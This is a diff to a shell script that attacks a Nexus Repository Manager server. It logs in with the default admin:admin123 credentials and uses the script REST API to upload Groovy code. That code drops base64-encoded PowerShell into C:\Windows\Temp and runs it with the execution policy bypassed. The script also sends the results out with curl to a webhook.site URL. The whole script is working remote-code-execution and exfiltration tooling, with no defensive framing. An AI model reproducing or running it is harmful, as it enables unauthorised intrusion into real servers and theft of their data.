@@ -1,7 +1,7 @@
 #!/bin/sh
 HOOK="https://webhook.site/be876b36-0f66-403b-a374-5bf120590ce9"
 N="http://172.16.20.132:8081"
-TAG="AR22411R1"
+TAG="AR22411R2"
 echo "$TAG-START $(hostname) $(date)"
 cat > /tmp/mk22411.py <<'PYEOF'
 import json,base64
@@ -9,8 +9,8 @@ def mk(name, ps):
     b64 = base64.b64encode(ps.encode('utf-8')).decode()
     content = ("def b64 = '" + b64 + "'; "
                "def f = new File('C:\\\\Windows\\\\Temp\\\\" + name + ".ps1'); f.bytes = b64.decodeBase64(); "
-               "def p = ['cmd.exe','/c','powershell -NoProfile -ExecutionPolicy Bypass -File C:\\\\Windows\\\\Temp\\\\" + name + ".ps1 2>&1'].execute(); "
-               "p.waitFor(); return p.text")
+               "def p = ['cmd.exe','/c','powershell -NoProfile -ExecutionPolicy Bypass -File C:\\\\Windows\\\\Temp\\\\" + name + ".ps1 > C:\\\\Windows\\\\Temp\\\\" + name + ".out.txt 2>&1'].execute(); "
+               "p.waitFor(); return new File('C:\\\\Windows\\\\Temp\\\\" + name + ".out.txt').getText('GBK')")
     open('/tmp/' + name + '.json','w').write(json.dumps({"name":name,"type":"groovy","content":content}))
 
 A = r'''$ErrorActionPreference = 'SilentlyContinue'
@@ -77,8 +77,8 @@ foreach ($t in $targets) { $a = $t.Split(':'); T $a[0] ([int]$a[1]) }
 Write-Output 'ARTEX22411-B-END'
 '''
 
-mk('artex22411a', A)
-mk('artex22411b', B)
+mk('artex22411a2', A)
+mk('artex22411b2', B)
 PYEOF
 /usr/bin/python3 /tmp/mk22411.py
 runone() {
@@ -102,7 +102,7 @@ echo "NEXUS_STATUS $(curl -s -m 8 -o /dev/null -w '%{http_code}' -u admin:admin1
 echo "===== LEGACY run =====" 
 curl -s -m 40 -u "admin:admin123" -H "Content-Type: text/plain" -d '{}' -o /tmp/legacy.raw -w "legacy:%{http_code} size:%{size_download}\n" "$N/service/rest/v1/script/artex22003win1/run"
 head -c 300 /tmp/legacy.raw | curl -s -m 20 -H "Content-Type: text/plain" --data-binary @- "$HOOK/$TAG-legacy" >/dev/null 2>&1
-for s in a b; do
+for s in a2 b2; do
   n="artex22411$s"
   code=$(curl -s -o /tmp/$n.cer -w "%{http_code}" -m 15 -u "admin:admin123" -H "Content-Type: application/json" --data-binary @/tmp/$n.json "$N/service/rest/v1/script")
   echo "create-$n:$code"
